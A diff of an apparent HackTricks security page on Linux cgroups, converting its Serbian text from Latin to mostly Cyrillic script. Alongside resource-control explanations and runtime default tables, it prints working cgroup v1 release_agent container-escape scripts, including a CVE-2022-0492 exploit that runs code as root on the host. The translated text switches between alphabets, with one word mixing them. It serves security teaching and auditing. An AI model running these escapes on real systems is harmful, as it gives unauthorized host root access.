@@ -2,79 +2,88 @@
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## Pregled
+## <span class="translation-source-anchor" id="overview"></span>Pregled
 
-Linux **control groups** su mehanizam kernela koji se koristi za grupisanje procesa radi obračuna, ograničavanja, određivanja prioriteta i sprovođenja pravila. Ako se namespaces uglavnom odnose na izolovanje prikaza resursa, cgroups se uglavnom koriste za upravljanje time **koliko** tih resursa određeni skup procesa sme da potroši i, u nekim slučajevima, **sa kojim klasama resursa** uopšte sme da stupa u interakciju. Containers se neprekidno oslanjaju na cgroups, čak i kada ih korisnik nikada direktno ne pregleda, jer je gotovo svakom modernom runtime-u potreban način da kaže kernelu: "ovi procesi pripadaju ovom workload-u, a na njih se primenjuju ova pravila za resurse".
+Linux **контролне групе** су механизам језгра који се користи за груписање процеса ради обрачуна, ограничавања, одређивања приоритета и спровођења правила. Ако су именски простори углавном намењени изоловању приказа ресурса, cgroups су првенствено намењени управљању тиме **колико** тих ресурса група процеса може да троши и, у неким случајевима, **са којим класама ресурса** уопште може да ступи у интеракцију. Контејнери се непрекидно ослањају на cgroups, чак и када корисник никада не завири у њих, јер је готово сваком савременом извршном окружењу потребан начин да каже језгру: „ови процеси припадају овом радном оптерећењу и на њих се примењују ова правила о ресурсима“.
 
-Zbog toga container engines smeštaju novi container u sopstveno cgroup podstablo. Kada se stablo procesa tamo nađe, runtime može da ograniči memoriju, ograniči broj PID-ova, odredi težinu korišćenja CPU-a, reguliše I/O i ograniči pristup uređajima. U production okruženju, ovo je ključno i za bezbednost u okruženjima sa više tenant-a i za osnovnu operativnu urednost. Container bez smislenih kontrola resursa može da iscrpi memoriju, preplavi sistem procesima ili monopolizuje CPU i I/O na načine koji host ili susedne workload-e čine nestabilnim.
+Зато механизми за контејнере смештају сваки нови контејнер у сопствено подстабло cgroup-а. Када се стабло процеса тамо нађе, извршно окружење може да ограничи меморију и број PID-ова, додели тежину употреби процесора, регулише улазно-излазне операције и ограничи приступ уређајима. У продукционом окружењу то је неопходно и за безбедност вишеструких корисника и за основно оперативно одржавање реда. Контејнер без смислених контрола ресурса може да исцрпи меморију, преплави систем процесима или монополизује процесор и улазно-излазне операције, чиме домаћин или суседна радна оптерећења постају нестабилни.
 
-Iz bezbednosne perspektive, cgroups su važni na dva odvojena načina. Prvo, loša ili nedostajuća ograničenja resursa omogućavaju jednostavne denial-of-service napade. Drugo, neke cgroup funkcije, naročito u starijim **cgroup v1** postavkama, istorijski su stvarale moćne breakout primitive kada su bile upisive iznutra container-a.
+Са становишта безбедности, cgroups су важне на два засебна начина. Прво, лоша или непостојећа ограничења ресурса омогућавају једноставне нападе ускраћивањем услуге. Друго, неке функције cgroups-а, нарочито у старијим поставкама **cgroup v1** , историјски су представљале моћне механизме за излазак из контејнера када им се могло писати изнутра.
 
-## v1 naspram v2
+## <span class="translation-source-anchor" id="v1-vs-v2"></span>v1 у односу на v2
 
-U upotrebi postoje dva glavna cgroup modela. **cgroup v1** izlaže više controller hijerarhija, a stariji exploit writeup-ovi često se zasnivaju na čudnim i ponekad previše moćnim semantikama koje su tamo dostupne. **cgroup v2** uvodi objedinjenu hijerarhiju i generalno čistije ponašanje. Moderne distribucije sve više preferiraju cgroup v2, ali mešovita ili legacy okruženja i dalje postoje, što znači da su oba modela i dalje relevantna pri analizi stvarnih sistema.
+У употреби су два главна модела cgroups-а. **cgroup v1** излаже више хијерархија контролера, а старији описи експлоатација често се баве необичним, а понекад и превише моћним семантикама које су тамо доступне. **cgroup v2** уводи јединственију хијерархију и углавном чистије понашање. Савремене дистрибуције све више дају предност cgroup v2, али мешовита и застарела окружења и даље постоје, што значи да су оба модела и даље важна при прегледу система у стварној употреби.
 
-Razlika je važna zato što su neke od najpoznatijih priča o container breakout-u, kao što je zloupotreba **`release_agent`** u cgroup v1, veoma specifično povezane sa starijim ponašanjem cgroup-a. Čitalac koji vidi cgroup exploit na blogu i zatim ga naslepo primeni na moderan sistem koji koristi isključivo cgroup v2 verovatno neće pravilno razumeti šta je na targetu zaista moguće.
+Ова разлика је важна зато што су неке од најпознатијих прича о изласку из контејнера, попут злоупотребе **`release_agent`** , веома специфично повезане са старијим понашањем cgroup-а v1. Читалац који на блогу наиђе на експлоатацију cgroup-а, па је затим слепо примени на савремени систем који користи само cgroup v2, вероватно ће погрешно разумети шта је на циљном систему заиста могуће.
 
-## Inspekcija
+## <span class="translation-source-anchor" id="inspection"></span>Преглед
 
-Najbrži način da vidite gde se nalazi vaša trenutna shell sesija jeste:
+Најбржи начин да видите где се налази ваша тренутна љуска јесте:
+
 ```bash
 cat /proc/self/cgroup
 findmnt -T /sys/fs/cgroup
 ```
-Datoteka `/proc/self/cgroup` prikazuje putanje cgroup-a povezane sa trenutnim procesom. Na modernom hostu sa cgroup v2 često ćete videti unified unos. Na starijim ili hibridnim hostovima možete videti više putanja kontrolera za v1. Kada saznate putanju, možete pregledati odgovarajuće datoteke u okviru `/sys/fs/cgroup` da biste videli ograničenja i trenutnu upotrebu.
 
-Na hostu sa cgroup v2 korisne su sledeće komande:
+Датотека `/proc/self/cgroup` приказује путање cgroup-а повезане са тренутним процесом. На савременом домаћину са cgroup v2 често ћете видети јединствену ставку. На старијим или хибридним домаћинима можете видети више путања контролера v1. Када сазнате путању, можете да прегледате одговарајуће датотеке унутар `/sys/fs/cgroup` да бисте видели ограничења и тренутну употребу ресурса.
+
+На хосту са cgroup v2 корисне су следеће команде:
+
 ```bash
 ls -l /sys/fs/cgroup
 cat /sys/fs/cgroup/cgroup.controllers
 cat /sys/fs/cgroup/cgroup.subtree_control
 ```
-Ove datoteke otkrivaju koji kontroleri postoje i koji su delegirani podređenim cgroup-ovima. Ovaj model delegiranja je važan u rootless okruženjima i okruženjima kojima upravlja systemd, gde runtime možda može da kontroliše samo podskup cgroup funkcionalnosti koji nadređena hijerarhija zaista delegira.
 
-## Lab
+Ове датотеке показују који контролери постоје и који су делегирани подређеним cgroup групама. Овај модел делегирања је важан у окружењима без root привилегија и окружењима којима управља systemd, где извршно окружење може да контролише само подскуп функционалности cgroup-а који му надређена хијерархија заиста делегира.
 
-Jedan od načina da se cgroups posmatraju u praksi jeste pokretanje memory-limited container-a:
+## <span class="translation-source-anchor" id="lab"></span>Вежба
+
+Један од начина да се cgroup групе посматрају у пракси јесте покретање контејнера са ограниченом меморијом:
+
 ```bash
 docker run --rm -it --memory=256m debian:stable-slim bash
 cat /proc/self/cgroup
 cat /sys/fs/cgroup/memory.max 2>/dev/null || cat /sys/fs/cgroup/memory.limit_in_bytes 2>/dev/null
 ```
-Možete takođe pokušati sa kontejnerom ograničenim po PID-u:
+
+Можете испробати и контејнер са ограниченим бројем PID-ова:
+
 ```bash
 docker run --rm -it --pids-limit=64 debian:stable-slim bash
 cat /sys/fs/cgroup/pids.max 2>/dev/null
 ```
-Ovi primeri su korisni jer pomažu da se runtime flag poveže sa kernel file interfejsom. Runtime ne primenjuje pravilo magijom; on upisuje relevantna cgroup podešavanja, a zatim prepušta kernelu da ih primeni na stablo procesa.
 
-## Upotreba runtime-a
+Ови примери су корисни јер помажу да се повеже заставица извршног окружења са интерфејсом датотека језгра. Извршно окружење не спроводи правило магијом; оно уписује одговарајућа подешавања cgroup-а, а затим препушта језгру да их спроведе над стаблом процеса.
 
-Docker, Podman, containerd i CRI-O oslanjaju se na cgroups kao deo normalnog rada. Razlike se obično ne odnose na to da li koriste cgroups, već na **to koje podrazumevane vrednosti biraju**, **kako sarađuju sa systemd-om**, **kako funkcioniše rootless delegacija** i **koliko konfiguracije kontroliše engine, a koliko orchestration nivo**.
+## <span class="translation-source-anchor" id="runtime-usage"></span>Употреба извршних окружења
 
-U Kubernetes-u, resource requests i limits na kraju postaju cgroup konfiguracija na node-u. Putanja od Pod YAML-a do kernel enforcement-a prolazi kroz kubelet, CRI runtime i OCI runtime, ali cgroups su i dalje kernel mehanizam koji konačno primenjuje pravilo. U Incus/LXC okruženjima cgroups se takođe intenzivno koriste, naročito zato što system containers često izlažu bogatije stablo procesa i operativna očekivanja sličnija VM-u.
+Docker, Podman, containerd и CRI-O се у свом уобичајеном раду ослањају на cgroup групе. Разлике обично нису у томе да ли користе cgroup групе, већ у томе **које подразумеване вредности бирају**, **како сарађују са systemd-ом**, **како функционише делегирање без root привилегија** и **колики део конфигурације контролише сам механизам, а колики слој оркестрације**.
 
-## Misconfigurations And Breakouts
+У Kubernetes-у се захтеви за ресурсе и ограничења на крају претварају у конфигурацију cgroup-а на чвору. Пут од YAML-а за Pod до спровођења правила у језгру пролази кроз kubelet, CRI извршно окружење и OCI извршно окружење, али cgroup групе су и даље механизам језгра који на крају примењује правило. У окружењима Incus/LXC-а, cgroup групе се такође интензивно користе, посебно зато што системски контејнери често излажу богатије стабло процеса и подразумевају оперативна очекивања сличнија виртуелним машинама.
 
-Klasična cgroup security priča odnosi se na writable **cgroup v1 `release_agent`** mehanizam. U tom modelu, ako attacker može da upisuje u odgovarajuće cgroup fajlove, uključi `notify_on_release` i kontroliše putanju sačuvanu u `release_agent`, kernel može na kraju da izvrši putanju koju je izabrao attacker u initial namespaces na hostu kada cgroup postane prazan. Zato stariji writeup-i posvećuju toliko pažnje writability-ju cgroup controller-a, mount opcijama i namespace/capability uslovima.
+## <span class="translation-source-anchor" id="misconfigurations-and-breakouts"></span>Погрешна конфигурација и пробоји
 
-Čak i kada `release_agent` nije dostupan, cgroup greške su i dalje važne. Preširok pristup uređajima može učiniti host uređaje dostupnim iz container-a. Nedostatak memory i PID limit-a može pretvoriti jednostavan code execution u host DoS. Slaba cgroup delegacija u rootless scenarijima takođe može navesti defendere da pretpostave da restrikcija postoji, iako runtime zapravo nikada nije mogao da je primeni.
+Класична прича о безбедности cgroup-а врти се око механизма **`release_agent` за cgroup v1** , у који је могуће уписивати. У том моделу, ако нападач може да уписује у одговарајуће датотеке cgroup-а, омогући `notify_on_release` и контролише путању сачувану у `release_agent`, језгро би могло да изврши путању коју је нападач изабрао у почетним именским просторима хоста када се cgroup испразни. Зато се у старијим текстовима толико пажње посвећује могућности уписивања у контролере cgroup-а, опцијама монтирања и условима везаним за именске просторе и могућности.
 
-### `release_agent` Background
+Чак и када `release_agent` није доступан, грешке у конфигурацији cgroup-а су и даље важне. Преширок приступ уређајима може учинити уређаје хоста доступним из контејнера. Недостајућа ограничења меморије и броја PID-ова могу једноставно извршавање кода претворити у DoS напад на хост. Слабо делегирање cgroup-а у сценаријима без root привилегија може и да наведе браниоце да погрешно претпоставе да ограничење постоји, иако извршно окружење никада није могло да га примени.
 
-`release_agent` technique primenjuje se samo na **cgroup v1**. Osnovna ideja je da, kada poslednji proces u cgroup-u izađe i kada je postavljeno `notify_on_release=1`, kernel izvršava program čija je putanja sačuvana u `release_agent`. To izvršavanje se odvija u **initial namespaces na hostu**, što writable `release_agent` pretvara u container escape primitive.
+### <span class="translation-source-anchor" id="release_agent-background"></span>Позадина механизма `release_agent`
 
-Da bi technique funkcionisala, attacker-u su uglavnom potrebni:
+Техника `release_agent` примењује се само на **cgroup v1**. Основна идеја је да, када последњи процес у cgroup-у изађе и постављено је `notify_on_release=1`, језгро извршава програм чија је путања сачувана у `release_agent`. То извршавање се одвија у **почетним именским просторима хоста**, због чега уписиви `release_agent` постаје средство за бекство из контејнера.
 
-- writable **cgroup v1** hierarchy
-- mogućnost kreiranja ili korišćenja child cgroup-a
-- mogućnost postavljanja `notify_on_release`
+Da bi tehnika uspela, napadaču su uglavnom potrebni:
+
+- hijerarhija **cgroup v1** koja omogućava upis
+- mogućnost pravljenja ili korišćenja podređene cgroup grupe
+- mogućnost postavljanja vrednosti `notify_on_release`
 - mogućnost upisivanja putanje u `release_agent`
-- putanja koja se iz perspektive hosta razrešava do executable fajla
+- putanja koja se iz perspektive hosta razrešava do izvršne datoteke
 
-### Classic PoC
+### <span class="translation-source-anchor" id="classic-poc"></span>Klasični PoC
 
-Istorijski one-liner PoC je:<sup>[[1]](#references)</sup>
+Istorijski PoC u jednom redu je:<sup>[[1]](#references)</sup>
+
 ```bash
 d=$(dirname $(ls -x /s*/fs/c*/*/r* | head -n1))
 mkdir -p "$d/w"
@@ -91,25 +100,31 @@ sh -c "echo 0 > $d/w/cgroup.procs"
 sleep 1
 cat /o
 ```
-Ovaj PoC upisuje putanju payload-a u `release_agent`, pokreće cgroup release, a zatim čita izlazni fajl generisan na hostu.
 
-### Walk-Through čitljiviji
+Ovaj PoC upisuje putanju do korisnog sadržaja u `release_agent`, pokreće oslobađanje cgroup grupe, a zatim čita izlaznu datoteku koju je generisao host.
 
-Ista ideja je lakša za razumevanje kada se podeli na korake.<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="readable-walk-through"></span>Pregled korak po korak
 
-1. Kreirajte i pripremite cgroup sa dozvolom za upis:
+Istu ideju je lakše razumeti kada se razloži na korake.<sup>[[1]](#references)</sup>
+
+1. Napravite cgroup grupu u koju može da se upisuje i pripremite je:
+
 ```bash
 mkdir /tmp/cgrp
 mount -t cgroup -o rdma cgroup /tmp/cgrp    # or memory if available in v1
 mkdir /tmp/cgrp/x
 echo 1 > /tmp/cgrp/x/notify_on_release
 ```
-2. Identifikujte putanju hosta koja odgovara datotečnom sistemu kontejnera:
+
+2. Odredite putanju na hostu koja odgovara sistemu datoteka kontejnera:
+
 ```bash
 host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
 echo "$host_path/cmd" > /tmp/cgrp/release_agent
 ```
-3. Postavite payload koji će biti vidljiv sa putanje hosta:
+
+3. Postavite korisni sadržaj koji će biti vidljiv kroz putanju na hostu:
+
 ```bash
 cat <<'EOF' > /cmd
 #!/bin/sh
@@ -117,17 +132,21 @@ ps aux > /output
 EOF
 chmod +x /cmd
 ```
-4. Pokrenite izvršavanje tako što ćete učiniti cgroup praznim:
+
+4. Pokrenite izvršavanje tako što ćete isprazniti cgroup grupu:
+
 ```bash
 sh -c "echo $$ > /tmp/cgrp/x/cgroup.procs"
 sleep 1
 cat /output
 ```
-Efekat je izvršavanje payload-a na strani hosta sa root privilegijama hosta. U stvarnom exploit-u, payload obično upisuje proof fajl, pokreće reverse shell ili menja stanje hosta.
 
-### Varijanta sa relativnom putanjom koja koristi `/proc/<pid>/root`
+Efekат је izvrшавање korisnog sadržaja na hostu sa privilegijama root korisnika na hostu. U stvarnom eksploitu, korisni sadržaj obično zapisuje datoteku kao dokaz, pokreće obrnutu ljusku ili menja stanje hosta.
 
-U nekim okruženjima putanja hosta do filesystem-a containera nije očigledna ili je sakrivena storage driver-om. U tom slučaju putanja payload-a može biti izražena kroz `/proc/<pid>/root/...`, gde je `<pid>` host PID koji pripada procesu u trenutnom containeru. To je osnova varijante brute-force napada sa relativnom putanjom:<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="relative-path-variant-using-procpidroot"></span>Varijanta sa relativnom putanjom pomoću `/proc/<pid>/root`
+
+U nekim okruženjima putanja na hostu do sistema datoteka kontejnera nije očigledna ili je skriva upravljački program skladišta. U tom slučaju putanja do korisnog sadržaja može se izraziti pomoću `/proc/<pid>/root/...`, gde je `<pid>` PID procesa na hostu koji pripada procesu u trenutnom kontejneru. To je osnova varijante sa grubom pretragom relativne putanje:<sup>[[2]](#references)</sup>
+
 ```bash
 #!/bin/sh
 
@@ -158,95 +177,106 @@ echo 1 > ${CGROUP_MOUNT}/${CGROUP_NAME}/notify_on_release
 TPID=1
 while [ ! -f ${OUTPUT_PATH} ]
 do
-if [ $((${TPID} % 100)) -eq 0 ]
-then
-echo "Checking pid ${TPID}"
-if [ ${TPID} -gt ${MAX_PID} ]
-then
-echo "Exiting at ${MAX_PID}"
-exit 1
-fi
-fi
-echo "/proc/${TPID}/root${PAYLOAD_PATH}" > ${CGROUP_MOUNT}/release_agent
-sh -c "echo \$\$ > ${CGROUP_MOUNT}/${CGROUP_NAME}/cgroup.procs"
-TPID=$((${TPID} + 1))
+  if [ $((${TPID} % 100)) -eq 0 ]
+  then
+    echo "Checking pid ${TPID}"
+    if [ ${TPID} -gt ${MAX_PID} ]
+    then
+      echo "Exiting at ${MAX_PID}"
+      exit 1
+    fi
+  fi
+  echo "/proc/${TPID}/root${PAYLOAD_PATH}" > ${CGROUP_MOUNT}/release_agent
+  sh -c "echo \$\$ > ${CGROUP_MOUNT}/${CGROUP_NAME}/cgroup.procs"
+  TPID=$((${TPID} + 1))
 done
 
 sleep 1
 cat ${OUTPUT_PATH}
 ```
-Relevantan trik ovde nije sam brute force, već oblik putanje: `/proc/<pid>/root/...` omogućava kernelu da razreši fajl unutar filesystema containera iz host namespace-a, čak i kada direktna putanja do host storage-a nije unapred poznata.
 
-### CVE-2022-0492 Variant
+Ovde je bitan trik oblik putanje, a ne sama gruba pretraga: `/proc/<pid>/root/...` omogućava kernelu da razreši datoteku unutar sistema datoteka kontejnera iz imenskog prostora hosta, čak i kada direktna putanja do skladišta na hostu unapred nije poznata.
 
-Godine 2022, CVE-2022-0492 je pokazao da upisivanje u `release_agent` u cgroup v1 nije ispravno proveravalo `CAP_SYS_ADMIN` u **initial** user namespace-u. Zbog toga je ova tehnika bila mnogo dostupnija na ranjivim kernelima, jer je proces containera koji je mogao da mount-uje cgroup hijerarhiju mogao da upiše `release_agent` bez prethodnih privilegija u host user namespace-u.<sup>[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="cve-2022-0492-variant"></span>Varijanta CVE-2022-0492
 
-Minimalni exploit:
+Godine 2022. CVE-2022-0492 je pokazao da se pri upisivanju u `release_agent` u cgroup v1 nije ispravno proveravalo da li postoji `CAP_SYS_ADMIN` u **početnom** korisničkom imenskom prostoru. Zbog toga je ova tehnika postala mnogo dostupnija na ranjivim kernelima, jer je proces u kontejneru koji je mogao da montira hijerarhiju cgroup mogao da upisuje u `release_agent`, a da prethodno nije imao privilegije u korisničkom imenskom prostoru hosta.<sup>[[3]](#references)</sup>
+
+Минимални експлоит:
+
 ```bash
 apk add --no-cache util-linux
 unshare -UrCm sh -c '
-mkdir /tmp/c
-mount -t cgroup -o memory none /tmp/c
-echo 1 > /tmp/c/notify_on_release
-echo /proc/self/exe > /tmp/c/release_agent
-(sleep 1; echo 0 > /tmp/c/cgroup.procs) &
-while true; do sleep 1; done
+  mkdir /tmp/c
+  mount -t cgroup -o memory none /tmp/c
+  echo 1 > /tmp/c/notify_on_release
+  echo /proc/self/exe > /tmp/c/release_agent
+  (sleep 1; echo 0 > /tmp/c/cgroup.procs) &
+  while true; do sleep 1; done
 '
 ```
-Na ranjivom kernelu, host izvršava `/proc/self/exe` sa root privilegijama hosta.
 
-Za praktičnu zloupotrebu, počnite proverom da li okruženje i dalje izlaže writable cgroup-v1 putanje ili opasan pristup uređajima:
+На рањивом кернелу, хост извршава `/proc/self/exe` са привилегијама root корисника на хосту.
+
+Да бисте практично проверили могућност злоупотребе, почните тако што ћете утврдити да ли окружење и даље излаже уписиве путање cgroup v1 или омогућава опасан приступ уређајима:
+
 ```bash
 mount | grep cgroup
 find /sys/fs/cgroup -maxdepth 3 -name release_agent 2>/dev/null -exec ls -l {} \;
 find /sys/fs/cgroup -maxdepth 3 -writable 2>/dev/null | head -n 50
 ls -l /dev | head -n 50
 ```
-Ako je `release_agent` prisutan i upisiv, već ste na teritoriji legacy-breakout-a:
+
+Ако је `release_agent` присутан и може да се уписује у њега, већ сте на терену класичног изласка из контејнера:
+
 ```bash
 find /sys/fs/cgroup -maxdepth 3 -name notify_on_release 2>/dev/null
 find /sys/fs/cgroup -maxdepth 3 -name cgroup.procs 2>/dev/null | head
 ```
-Ako sama cgroup putanja ne omogući escape, sledeća praktična upotreba često je denial of service ili reconnaissance:
+
+Ако путања cgroup-а сама по себи не омогућава излазак, следећа практична могућност је често ускраћивање услуге или извиђање:
+
 ```bash
 cat /sys/fs/cgroup/pids.max 2>/dev/null
 cat /sys/fs/cgroup/memory.max 2>/dev/null
 cat /sys/fs/cgroup/cpu.max 2>/dev/null
 ```
-Ove komande brzo pokazuju da li workload ima prostora za fork-bomb, agresivnu potrošnju memorije ili zloupotrebu upisivog legacy cgroup interfejsa.
 
-## Provere
+Ове команде брзо показују да ли радно оптерећење може да покрене форк-бомбу, интензивно троши меморију или злоупотреби уписиви застарели интерфејс cgroup-а.
 
-Prilikom pregleda targeta, svrha cgroup provera je da se utvrdi koji cgroup model se koristi, da li container vidi putanje kontrolera sa mogućnošću upisa i da li su stari breakout primitives, kao što je `release_agent`, uopšte relevantni.
+## <span class="translation-source-anchor" id="checks"></span>Provere
+
+Приликом анализе циља, сврха провера cgroup-а је да се утврди који се модел cgroup-а користи, да ли контејнеру постоје видљиве уписиве путање контролера и да ли су стари механизми за излазак, попут `release_agent`, уопште релевантни.
+
 ```bash
 cat /proc/self/cgroup                                      # Current process cgroup placement
 mount | grep cgroup                                        # cgroup v1/v2 mounts and mount options
 find /sys/fs/cgroup -maxdepth 3 -name release_agent 2>/dev/null   # Legacy v1 breakout primitive
 cat /proc/1/cgroup                                         # Compare with PID 1 / host-side process layout
 ```
+
 Šta je ovde zanimljivo:
 
-- Ako `mount | grep cgroup` prikazuje **cgroup v1**, stariji breakout writeups postaju relevantniji.
-- Ako `release_agent` postoji i dostupan je, to odmah vredi detaljnije istražiti.
-- Ako je vidljiva cgroup hijerarhija upisiva i container takođe ima jake capabilities, okruženje zaslužuje mnogo pažljiviji pregled.
+- Ако `mount | grep cgroup` прикаже **cgroup v1**, старија упутства за излазак из контејнера постају релевантнија.
+- Ако `release_agent` постоји и доступан је, то одмах заслужује детаљнију истрагу.
+- Ако је видљива хијерархија cgroup-а уписива, а контејнер има и моћне могућности, окружење заслужује много темељнију проверу.
 
-Ako otkrijete **cgroup v1**, upisive controller mount-ove i container koji takođe ima jake capabilities ili slabu seccomp/AppArmor zaštitu, toj kombinaciji treba posvetiti posebnu pažnju. cgroups se često posmatraju kao nezanimljiva tema upravljanja resursima, ali su istorijski bili deo nekih od najpoučnijih container escape chain-ova, upravo zato što granica između „kontrole resursa“ i „uticaja na host“ nije uvek bila tako jasna kao što se pretpostavljalo.
+Ако откријете **cgroup v1**, уписиве тачке монтирања контролера и контејнер који има и моћне могућности или слабу заштиту seccomp/AppArmor, ту комбинацију треба пажљиво испитати. cgroups се често сматрају досадном темом управљања ресурсима, али су историјски били део неких од најпоучнијих ланаца изласка из контејнера управо зато што граница између „контроле ресурса“ и „утицаја на хост“ није увек била тако јасна као што се претпостављало.
 
-## Podrazumevane postavke Runtime-a
+## <span class="translation-source-anchor" id="runtime-defaults"></span>Подразумевана подешавања окружења за извршавање
 
-| Runtime / platforma | Podrazumevano stanje | Podrazumevano ponašanje | Uobičajeno ručno slabljenje |
+| Окружење за извршавање / платформа | Подразумевано стање | Подразумевано понашање | Уобичајено ручно слабљење заштите |
 | --- | --- | --- | --- |
-| Docker Engine | Podrazumevano omogućen | Container-i se automatski smeštaju u cgroups; ograničenja resursa su opciona, osim ako se postave pomoću flag-ova | izostavljanje `--memory`, `--pids-limit`, `--cpus`, `--blkio-weight`; `--device`; `--privileged` |
-| Podman | Podrazumevano omogućen | `--cgroups=enabled` je podrazumevana vrednost; podrazumevane vrednosti za cgroup namespace variraju u zavisnosti od verzije cgroup-a (`private` na cgroup v2, `host` na nekim cgroup v1 postavkama) | `--cgroups=disabled`, `--cgroupns=host`, opuštena kontrola uređaja, `--privileged` |
-| Kubernetes | Podrazumevano omogućen kroz runtime | Podovi i container-i se smeštaju u cgroups pomoću node runtime-a; detaljna kontrola resursa zavisi od `resources.requests` / `resources.limits` | izostavljanje zahteva/ograničenja resursa, privileged pristup uređajima, pogrešna konfiguracija runtime-a na nivou host-a |
-| containerd / CRI-O | Podrazumevano omogućen | cgroups su deo uobičajenog upravljanja životnim ciklusom | direktne runtime konfiguracije koje ublažavaju kontrole uređaja ili izlažu nasleđene upisive cgroup v1 interfejse |
+| Docker Engine | Омогућено подразумевано | Контејнери се аутоматски смештају у cgroups; ограничења ресурса су опционална, осим ако се не задају помоћу заставица | изостављање `--memory`, `--pids-limit`, `--cpus`, `--blkio-weight`; `--device`; `--privileged` |
+| Podman | Подразумевано омогућено | `--cgroups=enabled` је подразумевана вредност; подразумевани простор имена cgroup-а зависи од верзије cgroup-а (`private` за cgroup v2, `host` у неким конфигурацијама cgroup v1) | `--cgroups=disabled`, `--cgroupns=host`, мање рестриктиван приступ уређајима, `--privileged` |
+| Kubernetes | Подразумевано омогућено преко окружења за извршавање | Извршно окружење чвора смешта подове и контејнере у cgroup групе; детаљна контрола ресурса зависи од `resources.requests` / `resources.limits` | изостављање захтева/ограничења ресурса, привилегован приступ уређајима, погрешна конфигурација извршног окружења на нивоу хоста |
+| containerd / CRI-O | Подразумевано омогућено | cgroup групе су део уобичајеног управљања животним циклусом | директне конфигурације извршног окружења које ублажавају контролу уређаја или излажу за писање доступне застареле интерфејсе cgroup v1 |
 
-Važna razlika je u tome što je **postojanje cgroup-a** obično podrazumevano, dok su **korisna ograničenja resursa** često opciona, osim ako nisu eksplicitno konfigurisana.
+Важна разлика је у томе што је **постојање cgroup групе** обично подразумевано, док су **корисна ограничења ресурса** често опционална, осим ако се изричито не конфигуришу.
 
-## Reference
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Razumevanje Docker container escape-ova](https://blog.trailofbits.com/2019/07/19/understanding-docker-container-escapes/)
-- [2] [Privileged Container Escape - Control Groups release_agent](http://blog.ajxchapman.com/containers/2020/11/19/privileged-container-escape.html)
-- [3] [Nova Linux ranjivost CVE-2022-0492 koja utiče na Cgroups: Mogu li container-i pobeći?](https://unit42.paloaltonetworks.com/cve-2022-0492-cgroups/)
+- [1] [Разумевање изласка из Docker контејнера](https://blog.trailofbits.com/2019/07/19/understanding-docker-container-escapes/)
+- [2] [Излазак из привилегованог контејнера — control_groups release_agent](https://blog.ajxchapman.com/posts/2020/11/19/privileged-container-escape.html)
+- [3] [Нова рањивост у Linux-у CVE-2022-0492 која погађа cgroup групе: могу ли контејнери да побегну?](https://unit42.paloaltonetworks.com/cve-2022-0492-cgroups/)
 
 {{#include ../../../../banners/hacktricks-training.md}}
